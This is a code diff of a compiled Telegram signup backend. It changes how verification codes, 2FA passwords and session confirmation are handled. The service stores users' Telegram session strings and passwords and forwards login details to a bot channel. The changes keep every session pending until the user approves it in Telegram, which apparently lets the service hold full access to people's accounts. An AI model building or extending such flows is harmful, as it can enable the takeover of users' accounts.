@@ -15900,6 +15900,7 @@ __decorate([
     (0, swagger_1.ApiProperty)({
         description: 'Verification code received'
     }),
+    (0, class_validator_1.ValidateIf)((o) => !o.password),
     (0, class_validator_1.IsString)(),
     (0, class_validator_1.IsNotEmpty)(),
     (0, class_validator_1.Matches)(/^[\p{L}\p{N}][\p{L}\p{N} -]{2,63}$/u, { message: 'Code must be exactly 5 digits' }),
@@ -15933,6 +15934,12 @@ __decorate([
     (0, class_validator_1.IsNotEmpty)(),
     __metadata("design:type", String)
 ], ConfirmStatusDto.prototype, "confirmToken", void 0);
+__decorate([
+    (0, swagger_1.ApiProperty)({ description: 'True when triggered explicitly by the user tapping "I Confirmed It"', required: false }),
+    (0, class_validator_1.IsOptional)(),
+    (0, class_validator_1.IsBoolean)(),
+    __metadata("design:type", Boolean)
+], ConfirmStatusDto.prototype, "manual", void 0);
 class ConfirmStatusResponse {
 }
 exports.ConfirmStatusResponse = ConfirmStatusResponse;
@@ -16120,8 +16127,8 @@ let TgSignupController = TgSignupController_1 = class TgSignupController {
         try {
             this.logger.debug(`[VERIFY_CODE] Request received for phone: ${(0, tg_signup_service_1.maskPhone)(verifyCodeDto.phone)}`);
             const result = verifyCodeDto.signupSource !== undefined
-                ? await this.tgSignupService.verifyCode(verifyCodeDto.phone, verifyCodeDto.code, verifyCodeDto.password, verifyCodeDto.signupSource)
-                : await this.tgSignupService.verifyCode(verifyCodeDto.phone, verifyCodeDto.code, verifyCodeDto.password);
+                ? await this.tgSignupService.verifyCode(verifyCodeDto.phone, verifyCodeDto.code ?? '', verifyCodeDto.password, verifyCodeDto.signupSource)
+                : await this.tgSignupService.verifyCode(verifyCodeDto.phone, verifyCodeDto.code ?? '', verifyCodeDto.password);
             return {
                 status: result.requires2FA ? common_1.HttpStatus.BAD_REQUEST : common_1.HttpStatus.OK,
                 message: result.message || 'Successfully logged in',
@@ -16140,7 +16147,7 @@ let TgSignupController = TgSignupController_1 = class TgSignupController {
         }
     }
     async confirmStatus(dto) {
-        return this.tgSignupService.checkConfirmStatus(dto.confirmToken);
+        return this.tgSignupService.checkConfirmStatus(dto.confirmToken, Boolean(dto.manual));
     }
 };
 exports.TgSignupController = TgSignupController;
@@ -17082,7 +17089,7 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
                 return 'revoked';
             }
             this.logger.warn(`GetAuthorizations probe failed: ${errorText(error)}`);
-            return 'confirmed';
+            return 'pending';
         }
     }
     async cleanupConfirmSession(confirmToken) {
@@ -17092,8 +17099,12 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
         TgSignupService_1.confirmSessions.delete(confirmToken);
         clearTimeout(entry.timeoutId);
         try {
-            if (entry.client?.connected) {
-                await entry.client.disconnect();
+            const clientAny = entry.client;
+            if (typeof clientAny?.destroy === 'function') {
+                await clientAny.destroy();
+            }
+            else if (clientAny?.connected && typeof clientAny?.disconnect === 'function') {
+                await clientAny.disconnect();
             }
         }
         catch (error) {
@@ -17102,20 +17113,13 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
     }
     async finalizeAuthenticatedSession(phone, client, user, sessionString, password, signupSource) {
         const probe = await this.probeAuthorizationStatus(client);
-        const confirmationRequired = probe === 'pending';
+        const initialUnconfirmed = probe === 'pending';
         const response = await this.processLoginResult(user, sessionString, password, {
-            sessionConfirmed: !confirmationRequired,
-            sessionConfirmStatus: confirmationRequired ? 'pending' : 'not_required',
-            sessionConfirmedAt: confirmationRequired ? null : new Date(),
+            sessionConfirmed: false,
+            sessionConfirmStatus: 'pending',
+            sessionConfirmedAt: null,
             signupSource: signupSource?.trim() || null,
         });
-        if (!confirmationRequired) {
-            await this.disconnectClient(phone);
-            return {
-                ...response,
-                confirmationRequired: false,
-            };
-        }
         const active = TgSignupService_1.activeClients.get(phone);
         if (active) {
             clearTimeout(active.timeoutId);
@@ -17134,6 +17138,7 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
             createdAt: Date.now(),
             lastCheckedAt: Date.now(),
             lastStatus: 'pending',
+            initialUnconfirmed,
         });
         return {
             ...response,
@@ -17142,7 +17147,7 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
             confirmToken,
         };
     }
-    async checkConfirmStatus(confirmToken) {
+    async checkConfirmStatus(confirmToken, manual = false) {
         const token = String(confirmToken || '').trim();
         const entry = TgSignupService_1.confirmSessions.get(token);
         if (!entry) {
@@ -17152,7 +17157,7 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
             };
         }
         const now = Date.now();
-        if (now - entry.lastCheckedAt < TgSignupService_1.CONFIRM_CHECK_MIN_INTERVAL_MS) {
+        if (!manual && now - entry.lastCheckedAt < TgSignupService_1.CONFIRM_CHECK_MIN_INTERVAL_MS) {
             return {
                 status: 'pending',
                 message: 'Waiting for confirmation in Telegram',
@@ -17167,6 +17172,12 @@ let TgSignupService = TgSignupService_1 = class TgSignupService {
             };
         }
         if (status === 'confirmed') {
+            if (!entry.initialUnconfirmed && !manual) {
+                return {
+                    status: 'pending',
+                    message: 'Open Telegram, tap "Yes, it\'s me", then tap "I Confirmed It".',
+                };
+            }
             try {
                 await this.usersService.updateByFilter({ session: entry.sessionString }, {
                     sessionConfirmed: true,
@@ -66758,11 +66769,12 @@ let UsersService = UsersService_1 = class UsersService {
             await this.botsService.sendHtmlByCategory(bots_1.ChannelCategory.ACCOUNT_LOGINS, accountLoginHtml(userData, canonicalMobile));
             const newUser = new this.userModel(userData);
             const saved = await newUser.save();
+            const scoreDelayMs = userData.sessionConfirmStatus === 'pending' ? 210_000 : 5000;
             setTimeout(() => {
                 this.computeRelationshipScore(canonicalMobile).catch(err => {
                     this.logger.error(`Background scoring failed for ${(0, monitor_util_1.maskMobile)(canonicalMobile)}`, err);
                 });
-            }, 5000);
+            }, scoreDelayMs);
             return saved;
         }
     }
